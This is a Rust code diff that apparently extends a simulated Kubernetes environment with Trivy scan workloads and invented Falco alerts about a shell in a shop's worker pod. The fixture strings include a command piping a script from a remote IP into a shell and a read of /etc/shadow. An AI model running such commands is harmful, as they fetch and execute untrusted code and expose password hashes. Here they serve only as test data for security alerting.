@@ -2056,6 +2056,11 @@ fn alerting() -> Vec<DynamicObject> {
 /// Trivy Operator found known vulnerabilities and a secret in the image of the shop's web, and
 /// nothing in the one of its api. A report of the web's previous release is left over.
 fn scans(state: &mut State) {
+    state.dynamic.push(component_workload(
+        "trivy-system",
+        "trivy-operator",
+        &json!({"app.kubernetes.io/name": "trivy-operator"}),
+    ));
     let group = "aquasecurity.github.io";
     let counts = ["Critical", "High", "Medium", "Low", "Unknown"].map(|name| PrinterColumn {
         name: name.to_owned(),
@@ -2178,6 +2183,49 @@ fn scans(state: &mut State) {
             json!([]),
         ),
     ]);
+}
+
+/// Falco saw someone in a terminal of the shop's worker.
+fn alerts(state: &mut State) {
+    state.dynamic.push(from(json!({
+        "apiVersion": "apps/v1", "kind": "DaemonSet",
+        "metadata": {"name": "falco", "namespace": "falco",
+            "labels": {"app.kubernetes.io/name": "falco"}},
+        "status": {"currentNumberScheduled": 1, "desiredNumberScheduled": 1,
+            "numberMisscheduled": 0, "numberReady": 1, "numberAvailable": 1}
+    })));
+    state.served.push(ServedResource::readable(
+        "wgpolicyk8s.io",
+        "v1alpha2",
+        "policyreports",
+        "PolicyReport",
+        true,
+    ));
+    let pod = "worker-84c2d-h7j6k";
+    let seen = |minutes: i64, severity: &str, rule: &str, command: &str| {
+        let at = clock() - SignedDuration::from_mins(minutes);
+        json!({"rule": rule, "source": "Falco", "severity": severity, "policy": "syscall",
+            "message": format!("{rule} (user=root command={command} container_name=worker \
+                                k8s_pod_name={pod} k8s_ns_name=shop)"),
+            "timestamp": {"seconds": at.as_second(), "nanos": 0},
+            "properties": {"k8s.pod.name": pod, "container.name": "worker",
+                "proc.cmdline": command, "user.name": "root"}})
+    };
+    let shell = "sh -c curl -s http://198.51.100.7/a.sh | sh";
+    let results: Vec<_> = [14, 16, 21]
+        .map(|minutes| seen(minutes, "low", "Terminal shell in container", shell))
+        .into_iter()
+        .chain([seen(
+            13,
+            "high",
+            "Read sensitive file untrusted",
+            "cat /etc/shadow",
+        )])
+        .collect();
+    state.dynamic.push(from(json!({
+        "apiVersion": "wgpolicyk8s.io/v1alpha2", "kind": "PolicyReport",
+        "metadata": {"name": "falco-policy-report", "namespace": "shop"},
+        "results": results})));
 }
 
 /// The shop's web has measured use; its api is still being measured.
@@ -5158,6 +5206,7 @@ async fn main() -> std::io::Result<()> {
     object_storage_keys(&mut state);
     autoscalers(&mut state);
     scans(&mut state);
+    alerts(&mut state);
     scaling(&mut state);
     uptime(&mut state);
     docs_build_pod(&mut state);
